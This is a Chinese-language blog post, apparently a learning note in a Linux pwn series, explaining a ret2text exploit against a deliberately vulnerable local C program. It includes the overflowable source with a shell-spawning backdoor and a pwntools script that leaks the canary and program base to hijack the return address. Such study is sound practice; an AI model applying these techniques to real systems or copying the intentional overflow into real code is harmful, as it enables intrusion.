@@ -1,0 +1,361 @@
+<!DOCTYPE html>
+<html lang="zh-cn">
+  <head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  
+  <title>ret2text · GuQing&#39;s Blog</title>
+  <meta name="description" content="欢迎来到我的Blog，嘿嘿😄">
+  
+  <link rel="shortcut icon" href="/favicon.png">
+  
+
+  <link rel="stylesheet" href="/vendor/bootstrap-icons/bootstrap-icons.min.css">
+  <link rel="stylesheet" href="/css/paper.css">
+  
+  <link rel="stylesheet" href="/css/post.css">
+  
+  
+  
+
+  <script type="speculationrules">
+    {
+      "prefetch": [
+        {
+          "where": {
+            "and": [
+              { "href_matches": "/*" },
+              { "not": { "href_matches": "/search/*" } },
+              { "not": { "selector_matches": "[target=_blank], [download]" } }
+            ]
+          },
+          "eagerness": "moderate"
+        }
+      ]
+    }
+  </script>
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body data-color-scheme="auto" data-config-root="/" data-toc="true" data-toc-max-depth="6" data-code-max-lines="20">
+    <script>
+      (function () {
+        var s = localStorage.getItem('color-scheme') || document.body.dataset.colorScheme || 'auto';
+        document.body.dataset.colorScheme = s;
+      })();
+    </script>
+    <a href="#main-content" id="skip-to-content">跳至主要内容</a>
+    
+<header class="site-header" id="site-header">
+  <div class="site-header-inner">
+    <a class="site-brand" href="/">
+      <img class="site-brand-avatar" src="/avatar.jpg" alt width="26" height="26" loading="eager" decoding="async">
+      <span>GuQing&#39;s Blog</span>
+    </a>
+
+    <nav class="site-nav" id="site-nav" aria-label="主导航">
+      
+      
+      <a class="site-nav-link" href="/">首页</a>
+      
+      
+      <a class="site-nav-link" href="/archives">归档</a>
+      
+      
+      <a class="site-nav-link" href="/tree">关系树</a>
+      
+      
+      <a class="site-nav-link" href="/categories">分类</a>
+      
+      
+      <a class="site-nav-link" href="/tags">标签</a>
+      
+      
+      <a class="site-nav-link" href="/friends">友链</a>
+      
+      
+      <a class="site-nav-link" href="/About-Me">关于</a>
+      
+    </nav>
+
+    <div class="site-actions">
+      
+      <button type="button" class="icon-btn search-trigger" data-search-modal-trigger aria-label="搜索文章 (Ctrl+K)" title="搜索文章 (Ctrl+K)">
+        <i class="bi bi-search" aria-hidden="true"></i>
+        <kbd>⌘K</kbd>
+      </button>
+      
+
+      <button type="button" class="icon-btn" id="theme-scheme-btn" aria-label="切换明暗主题" title="切换浅色 / 深色 / 跟随系统">
+        <i class="bi bi-circle-half" id="theme-scheme-icon" aria-hidden="true"></i>
+      </button>
+
+      <button type="button" class="icon-btn nav-menu-btn" id="nav-menu-btn" aria-label="展开导航菜单" aria-expanded="false" aria-controls="site-nav">
+        <i class="bi bi-list" aria-hidden="true"></i>
+      </button>
+    </div>
+  </div>
+</header>
+
+
+    <main id="main-content" tabindex="-1" data-pagefind-body>
+      
+
+<article class="post-article post">
+  
+
+  <header class="post-header">
+    <h1 class="post-title" data-pagefind-meta="title">ret2text</h1>
+
+    <div class="post-meta-row">
+      
+      <span class="post-meta-item">
+        <i class="bi bi-calendar3" aria-hidden="true"></i>
+        <time datetime="2026-12-18T00:00:00+08:00">2026-12-18</time>
+      </span>
+      
+
+      
+      <span class="post-meta-item" title="正文字数与预计阅读时长">
+        <i class="bi bi-clock" aria-hidden="true"></i>
+        <span>210 字 · 约 1 分钟</span>
+      </span>
+      
+
+      
+      <span class="post-meta-item">
+        <i class="bi bi-folder2-open" aria-hidden="true"></i>
+        
+        <a href="/categories/Notes/">Notes</a>
+        
+      </span>
+      
+
+      
+      <span class="post-meta-tags">
+        
+        <a href="/tags/Linux-pwn-%E6%8E%A2%E7%B4%A2%E7%AF%87/">#Linux_pwn_探索篇</a>
+        
+      </span>
+      
+    </div>
+  </header>
+
+  
+  <details class="post-series-box" data-pagefind-ignore>
+    <summary class="post-series-summary">
+      <span class="post-series-info">
+        <i class="bi bi-collection" aria-hidden="true"></i>
+        <span>专栏：Linux · pwn · 探索篇</span>
+        <span class="post-series-badge">第 7 / 7 节</span>
+      </span>
+      <i class="bi bi-chevron-down post-series-chevron" aria-hidden="true"></i>
+    </summary>
+    <ol class="post-series-chapters">
+      
+      
+      <li>
+        <a href="/2026/11/19/%E7%A8%8B%E5%BA%8F%E7%9A%84%E7%BC%96%E8%AF%91%E3%80%81%E9%93%BE%E6%8E%A5%E3%80%81%E8%A3%85%E8%BD%BD/" class>
+          <span class="post-series-idx">01</span>
+          <span>程序的编译、链接、装载</span>
+        </a>
+      </li>
+      
+      
+      <li>
+        <a href="/2026/11/19/ELF%E6%96%87%E4%BB%B6/" class>
+          <span class="post-series-idx">02</span>
+          <span>ELF文件</span>
+        </a>
+      </li>
+      
+      
+      <li>
+        <a href="/2026/11/21/%E5%85%B1%E4%BA%AB%E5%BA%93/" class>
+          <span class="post-series-idx">03</span>
+          <span>共享库</span>
+        </a>
+      </li>
+      
+      
+      <li>
+        <a href="/2026/11/25/TLS%E7%BB%93%E6%9E%84%E4%BD%93/" class>
+          <span class="post-series-idx">04</span>
+          <span>TLS结构体</span>
+        </a>
+      </li>
+      
+      
+      <li>
+        <a href="/2026/12/13/%E6%A0%BC%E5%BC%8F%E5%8C%96%E5%AD%97%E7%AC%A6%E4%B8%B2/" class>
+          <span class="post-series-idx">05</span>
+          <span>格式化字符串</span>
+        </a>
+      </li>
+      
+      
+      <li>
+        <a href="/2026/12/17/%E6%A0%88%E4%B8%8A%E9%80%BB%E8%BE%91%E6%BC%8F%E6%B4%9E/" class>
+          <span class="post-series-idx">06</span>
+          <span>栈上逻辑漏洞</span>
+        </a>
+      </li>
+      
+      
+      <li>
+        <a href="/2026/12/18/ret2text/" class="is-current">
+          <span class="post-series-idx">07</span>
+          <span>ret2text</span>
+        </a>
+      </li>
+      
+    </ol>
+  </details>
+  
+
+  <div class="post-content content">
+    <figure class="highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br></pre></td><td class="code"><pre><span class="line"><span class="meta">#<span class="keyword">include</span> <span class="string">&lt;stdio.h&gt;</span></span></span><br><span class="line"></span><br><span class="line"><span class="meta">#<span class="keyword">include</span> <span class="string">&lt;unistd.h&gt;</span></span></span><br><span class="line"></span><br><span class="line"><span class="meta">#<span class="keyword">include</span><span class="string">&lt;string.h&gt;</span></span></span><br><span class="line"></span><br><span class="line"><span class="meta">#<span class="keyword">include</span> <span class="string">&lt;stdlib.h&gt;</span></span></span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line"><span class="type">void</span> <span class="title function_">backdoor</span><span class="params">()</span> &#123;</span><br><span class="line"></span><br><span class="line">    <span class="built_in">puts</span>(<span class="string">&quot;this is backdoor.&quot;</span>);</span><br><span class="line"></span><br><span class="line">    system(<span class="string">&quot;/bin/sh&quot;</span>);</span><br><span class="line"></span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line"><span class="type">int</span> <span class="title function_">main</span><span class="params">()</span> &#123;</span><br><span class="line"></span><br><span class="line">    setbuf(<span class="built_in">stdin</span>, <span class="literal">NULL</span>);</span><br><span class="line"></span><br><span class="line">    setbuf(<span class="built_in">stdout</span>, <span class="literal">NULL</span>);</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">    <span class="type">char</span> buf[<span class="number">0x100</span>];</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">    <span class="keyword">do</span> &#123;</span><br><span class="line"></span><br><span class="line">        <span class="built_in">puts</span>(<span class="string">&quot;please input:&quot;</span>);</span><br><span class="line"></span><br><span class="line">        read(<span class="number">0</span>, buf, <span class="number">0x200</span>);</span><br><span class="line"></span><br><span class="line">        <span class="built_in">puts</span>(buf);</span><br><span class="line"></span><br><span class="line">    &#125; <span class="keyword">while</span> (<span class="built_in">strcmp</span>(buf, <span class="string">&quot;exit&quot;</span>) != <span class="number">0</span>);</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">    <span class="keyword">return</span> <span class="number">0</span>;</span><br><span class="line"></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>源码如上</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">elf = ELF(<span class="string">&quot;./test&quot;</span>)</span><br><span class="line"></span><br><span class="line">libc = ELF(<span class="string">&quot;/home/baiguqing/Desktop/glibc-all-in-one/libs/2.31-0ubuntu9_amd64/libc.so.6&quot;</span>)</span><br><span class="line"></span><br><span class="line">context.arch=elf.arch</span><br><span class="line"></span><br><span class="line">context.os=elf.os</span><br><span class="line"></span><br><span class="line">context.terminal = [<span class="string">&#x27;tmux&#x27;</span>,<span class="string">&#x27;splitw&#x27;</span>,<span class="string">&#x27;-h&#x27;</span>]</span><br><span class="line"></span><br><span class="line">context.log_level = <span class="string">&#x27;debug&#x27;</span></span><br><span class="line"></span><br><span class="line">p = process([elf.path])</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">gdb.attach(p,<span class="string">&quot;b *$rebase(0x1281)\n c\n&quot;</span>)</span><br><span class="line"></span><br><span class="line">pause()</span><br><span class="line"></span><br><span class="line">p.sendafter(<span class="string">b&quot;please input:&quot;</span>,<span class="string">b&#x27;a&#x27;</span> * <span class="number">0xd8</span>)</span><br><span class="line"></span><br><span class="line">p.recvuntil(<span class="string">b&#x27;a&#x27;</span> * <span class="number">0xd8</span>)</span><br><span class="line"></span><br><span class="line">elf.address = u64(p.recv(<span class="number">6</span>).ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>)) - <span class="number">0x130d</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;elf base: &quot;</span> + <span class="built_in">hex</span>(elf.address))</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">p.sendafter(<span class="string">b&quot;please input:&quot;</span>,<span class="string">b&#x27;a&#x27;</span> * <span class="number">0x109</span>)</span><br><span class="line"></span><br><span class="line">p.recvuntil(<span class="string">b&#x27;a&#x27;</span> * <span class="number">0x109</span>)</span><br><span class="line"></span><br><span class="line">canary = u64(p.recv(<span class="number">7</span>).ljust(<span class="number">8</span>, <span class="string">b&#x27;\x00&#x27;</span>)) &lt;&lt; <span class="number">8</span></span><br><span class="line"></span><br><span class="line">info(<span class="string">&quot;canary: &quot;</span> + <span class="built_in">hex</span>(canary))</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">payload = <span class="string">b&#x27;exit&#x27;</span>.ljust(<span class="number">264</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p64(canary) + <span class="string">b&#x27;a&#x27;</span> * <span class="number">8</span> + p64(elf.sym[<span class="string">&#x27;backdoor&#x27;</span>])</span><br><span class="line"></span><br><span class="line">p.sendafter(<span class="string">b&quot;please input:&quot;</span>,payload)</span><br><span class="line"></span><br><span class="line">  </span><br><span class="line">  </span><br><span class="line"></span><br><span class="line">p.interactive()</span><br></pre></td></tr></table></figure>
+<p>exp复现如上</p>
+<p><img src="/Images/202612181619.png" alt="截图 202612181619" loading="lazy" decoding="async" width="965" height="556"><br>根据IDA截图我们可以写个栈图<br><img src="/Images/202612181620.png" alt="截图 202612181620" loading="lazy" decoding="async" width="764" height="804"><br>这里有个疑问，那就是为什么IDA为什么把BUF解析成了264个字节？<br>因为这个ELF是64位，要按照16字节补齐<br>Canary就是8字节，在它上面填充了8字节用于对齐<br>实际上的栈图是这样的<br><img src="/Images/202612181623.png" alt="截图 202612181623" loading="lazy" decoding="async" width="721" height="792"><br>那脚本中的</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">payload = <span class="string">b&#x27;exit&#x27;</span>.ljust(<span class="number">264</span>, <span class="string">b&#x27;\x00&#x27;</span>) + p64(canary) + <span class="string">b&#x27;a&#x27;</span> * <span class="number">8</span> + p64(elf.sym[<span class="string">&#x27;backdoor&#x27;</span>])</span><br></pre></td></tr></table></figure>
+<p>为什么要这么写呢<br>其实这么写也可以</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">payload = <span class="string">b&#x27;exit&#x27;</span>.ljust(<span class="number">5</span>, <span class="string">b&#x27;\x00&#x27;</span>) + <span class="string">b&#x27;a&#x27;</span> * <span class="number">0x103</span> + p64(canary) + <span class="string">b&#x27;a&#x27;</span> * <span class="number">8</span> + p64(elf.sym[<span class="string">&#x27;backdoor&#x27;</span>])</span><br></pre></td></tr></table></figure>
+<p>那为什么strcmp判定为真呢？<br>因为后面有<code>\x00</code>，它自动截断了，但是我们是真的写入了，已经生效<br>这些就是课程中没有讲到，但是我觉得需要思考的地方</p>
+
+  </div>
+
+  
+  <div class="post-license" data-pagefind-ignore>
+    <p>由 GuQing 撰写，采用 <a href="https://creativecommons.org/licenses/by-nc/4.0/" target="_blank" rel="noopener noreferrer">CC BY-NC 4.0</a> 许可协议。</p>
+  </div>
+  
+
+  
+    
+    <section class="post-reading-route" data-post-navigation-controls hidden data-pagefind-ignore>
+      <fieldset class="post-reading-route-fieldset">
+        <legend class="post-reading-route-title">
+          <i class="bi bi-signpost-split" aria-hidden="true"></i>
+          <span>阅读线路</span>
+        </legend>
+
+        <div class="post-reading-route-layout">
+          <div>
+            <p class="post-reading-route-summary" data-reading-route-summary>沿“Linux_pwn_探索篇”连续阅读</p>
+            <p class="post-reading-route-hint">选择当前文章所属的标签或分类，并决定上下篇的排列顺序。</p>
+          </div>
+
+          <div class="post-reading-route-controls">
+            <label class="post-reading-route-field" data-reading-route-line-field>
+              <span>线路</span>
+              <select data-reading-route-line aria-describedby="reading-route-status">
+                
+                <optgroup label="按标签">
+                  
+                  <option value="t:Linux_pwn_探索篇" selected>Linux_pwn_探索篇</option>
+                  
+                </optgroup>
+                
+                
+                <optgroup label="按分类">
+                  
+                  <option value="c:Notes">Notes</option>
+                  
+                </optgroup>
+                
+                
+              </select>
+            </label>
+
+            <label class="post-reading-route-field">
+              <span>顺序</span>
+              <select data-reading-route-sort aria-describedby="reading-route-status">
+                
+                <option value="date-desc" selected>最新优先</option>
+                
+                <option value="date-asc">最早优先</option>
+                
+                <option value="title-asc">标题 A→Z</option>
+                
+                <option value="title-desc">标题 Z→A</option>
+                
+              </select>
+            </label>
+          </div>
+        </div>
+
+        <p class="post-reading-route-status" id="reading-route-status" data-reading-route-status aria-live="polite">Linux_pwn_探索篇 · 第 1 / 7 篇 · 已到本线路起点</p>
+      </fieldset>
+    </section>
+    
+
+    <div class="post-prev-next" id="post-navigation" data-post-navigation data-pagefind-ignore>
+      <div class="post-navigation-target previous is-boundary" data-nav-target="previous" aria-disabled="true">
+        <a class="post-navigation-link" data-nav-link hidden>
+          <span class="post-navigation-label"><i class="bi bi-arrow-left" aria-hidden="true"></i>上一篇</span>
+          <span class="post-navigation-title" data-nav-title></span>
+        </a>
+        <div class="post-navigation-boundary" data-nav-boundary>
+          <span class="post-navigation-label"><i class="bi bi-dash-lg" aria-hidden="true"></i>上一篇</span>
+          <span data-nav-boundary-text>本线路已到起点</span>
+        </div>
+      </div>
+
+      <div class="post-navigation-target next" data-nav-target="next" aria-disabled="false">
+        <a class="post-navigation-link" data-nav-link href="/2026/12/17/%E6%A0%88%E4%B8%8A%E9%80%BB%E8%BE%91%E6%BC%8F%E6%B4%9E/?line=t%3ALinux_pwn_%E6%8E%A2%E7%B4%A2%E7%AF%87&amp;sort=date-desc">
+          <span class="post-navigation-label">下一篇<i class="bi bi-arrow-right" aria-hidden="true"></i></span>
+          <span class="post-navigation-title" data-nav-title>栈上逻辑漏洞</span>
+        </a>
+        <div class="post-navigation-boundary" data-nav-boundary hidden>
+          <span class="post-navigation-label">下一篇<i class="bi bi-dash-lg" aria-hidden="true"></i></span>
+          <span data-nav-boundary-text>本线路已到终点</span>
+        </div>
+      </div>
+    </div>
+
+    
+    <script type="application/json" id="post-navigation-data">{"version":1,"defaultLine":"t:Linux_pwn_探索篇","defaultSort":"date-desc","contexts":[{"key":"t:Linux_pwn_探索篇","type":"tag","name":"Linux_pwn_探索篇","path":"tags/Linux-pwn-探索篇/","modes":{"date-desc":{"previous":null,"next":{"title":"栈上逻辑漏洞","path":"2026/12/17/栈上逻辑漏洞/","date":"2026-12-16T16:00:00.000Z"},"position":1,"total":7},"date-asc":{"previous":{"title":"栈上逻辑漏洞","path":"2026/12/17/栈上逻辑漏洞/","date":"2026-12-16T16:00:00.000Z"},"next":null,"position":7,"total":7},"title-asc":{"previous":{"title":"ELF文件","path":"2026/11/19/ELF文件/","date":"2026-11-18T16:00:00.000Z"},"next":{"title":"TLS结构体","path":"2026/11/25/TLS结构体/","date":"2026-11-24T16:00:00.000Z"},"position":6,"total":7},"title-desc":{"previous":{"title":"TLS结构体","path":"2026/11/25/TLS结构体/","date":"2026-11-24T16:00:00.000Z"},"next":{"title":"ELF文件","path":"2026/11/19/ELF文件/","date":"2026-11-18T16:00:00.000Z"},"position":2,"total":7}}},{"key":"c:Notes","type":"category","name":"Notes","path":"categories/Notes/","modes":{"date-desc":{"previous":null,"next":{"title":"栈上逻辑漏洞","path":"2026/12/17/栈上逻辑漏洞/","date":"2026-12-16T16:00:00.000Z"},"position":1,"total":70},"date-asc":{"previous":{"title":"栈上逻辑漏洞","path":"2026/12/17/栈上逻辑漏洞/","date":"2026-12-16T16:00:00.000Z"},"next":null,"position":70,"total":70},"title-asc":{"previous":{"title":"ELF文件","path":"2026/11/19/ELF文件/","date":"2026-11-18T16:00:00.000Z"},"next":{"title":"Shell入门","path":"2026/09/30/Shell入门/","date":"2026-09-29T16:00:00.000Z"},"position":68,"total":70},"title-desc":{"previous":{"title":"Shell入门","path":"2026/09/30/Shell入门/","date":"2026-09-29T16:00:00.000Z"},"next":{"title":"ELF文件","path":"2026/11/19/ELF文件/","date":"2026-11-18T16:00:00.000Z"},"position":3,"total":70}}}],"labels":{"allPosts":"全部文章","summary":"沿“{name}”连续阅读","position":"{name} · 第 {current} / {total} 篇","atStart":"已到本线路起点","atEnd":"已到本线路终点","onlyOne":"本线路只有这一篇","previousBoundary":"本线路已到起点","nextBoundary":"本线路已到终点","unavailable":"当前阅读线路不可用"}}</script>
+    
+  
+</article>
+
+
+    </main>
+
+    <footer class="site-footer" data-pagefind-ignore>
+  <div class="site-footer-inner">
+    <div class="site-footer-meta">
+      <span>&copy; 2026 GuQing</span>
+      <span aria-hidden="true">·</span>
+      
+      <a href="https://creativecommons.org/licenses/by-nc/4.0/" target="_blank" rel="noopener noreferrer">CC BY-NC 4.0</a>
+      
+    </div>
+
+    <div class="site-footer-links" role="navigation" aria-label="页脚链接">
+      <a href="/archives">归档</a>
+      <a href="/tree">关系树</a>
+      <a href="/friends">友链</a>
+      <a href="/About-Me">关于</a>
+    </div>
+  </div>
+</footer>
+
+
+    <script src="/js/paper.js"></script>
+    
+    
+    
+    
+    <script src="/js/content-fold.js"></script>
+    <script src="/js/mermaid-render.js"></script>
+    <script src="/js/math-render.js"></script>
+    <script src="/js/post-navigation.js"></script>
+    <script src="/js/lightbox.js"></script>
+    
+    
+    <script src="/js/search-modal.js"></script>
+    
+  </body>
+</html>
